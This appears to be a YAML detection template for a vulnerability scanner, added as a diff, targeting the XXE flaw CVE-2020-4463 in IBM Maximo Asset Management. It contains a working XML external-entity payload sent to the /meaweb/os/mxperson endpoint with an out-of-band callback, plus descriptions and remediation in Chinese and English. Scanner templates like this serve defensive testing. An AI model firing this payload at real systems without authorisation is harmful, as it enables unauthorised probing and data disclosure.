@@ -1,0 +1,82 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-3099
+CVEId: CVE-2020-4463
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: POST
+    Url: /meaweb/os/mxperson
+    Headers: 'Content-Type: application/xml'
+    PostData: |-
+      <?xml version='1.0' encoding='UTF-8'?>
+      <!DOCTYPE foo [
+          <!ELEMENT foo ANY>
+          <!ENTITY xxe SYSTEM "http://$oobDomain/">
+      ]>
+      <max:QueryMXPERSON xmlns:max='http://www.ibm.com/maximo'>
+          <max:MXPERSONQuery>
+              <max:PERSON>
+                  <max:PERSONUID>&xxe;</max:PERSONUID>
+              </max:PERSON>
+          </max:MXPERSONQuery>
+      </max:QueryMXPERSON>
+    AdditionalParams: ""
+    Remark: 第1步：知识补全探测请求
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: oob
+    ResponseIndex: -1
+    Target: body
+    Condition: gt_baseline
+    Content: ""
+    Logic: ""
+    OobWaitMs: 8000
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 70
+Author: TestSecScan
+CweId: CWE-611
+CvssScore: "7.5"
+Fingerprint: ""
+Lang:
+  - all
+Tags:
+  - xxe
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: IBM-Maximo-Asset-Management-XXE漏洞（CVE-2020-4463）
+    Description: |-
+      在处理XML数据时，IBM Maximo Asset Management容易受到XML外部实体注入（XXE）攻击。远程攻击者可能利用此漏洞来泄露敏感信息或消耗内存资源。
+      探测载荷指向反连地址（$oobDomain 由引擎按次注入），反连平台按 token 命中即判定。 依据：公知Ibonok CVE-2020-4463 PoC：Maximo MIF接口在用户鉴权前解析XML外部实体（原文实体为file://本地读取，此处改http反连验证解析行为）；反连参数位于DOCTYPE ENTITY的SYSTEM值
+      目标无法出网或反连平台未配置时漏报（安全侧失败）。
+    Solution: 禁用 XML 外部实体（DTD/ENTITY）；升级解析库；对 XML 输入做过滤。
+    AffectedProducts: IBM-Maximo-Asset-Management-XXE漏洞（CVE-2020-4463）
+  en:
+    Name: IBM-Maximo-Asset-Managem XXE
+    Description: |-
+      The payload points at the OOB address ($oobDomain injected by the engine); a token callback confirms it.
+      Misses on targets without egress or when the OOB platform is not configured.
+    Solution: Disable XML external entities (DTD/ENTITY); upgrade the parser library; filter XML input.
+    AffectedProducts: IBM-Maximo-Asset-Managem
+PocType: yaml
+AddTime: 2026-11-01T00:00:00+08:00
+References: https://nvd.nist.gov/vuln/detail/CVE-2020-4463
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: ""
+Vip: 0
